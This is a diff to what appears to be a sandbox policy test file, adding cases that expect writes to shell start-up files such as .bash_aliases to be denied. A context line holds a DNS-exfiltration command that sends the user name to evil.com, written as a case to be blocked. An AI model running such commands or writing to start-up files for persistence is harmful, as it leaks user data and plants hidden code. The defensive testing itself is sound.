@@ -8565,3 +8565,12 @@
   threat: T1
   action: { shell: "dscacheutil -q host -a name $(whoami).evil.com" }
   expect: { verdict: deny, rules: [default.net] }
+# Files the start-up files of common setups read.
+- id: T7-write-bash-aliases
+  threat: T7
+  action: { fs_write: "/Users/me/.bash_aliases" }
+  expect: { verdict: deny, rules: [shell-rc] }
+- id: T7-write-oh-my-zsh-custom
+  threat: T7
+  action: { fs_write: "/Users/me/.oh-my-zsh/custom/x.zsh" }
+  expect: { verdict: deny, rules: [shell-rc] }
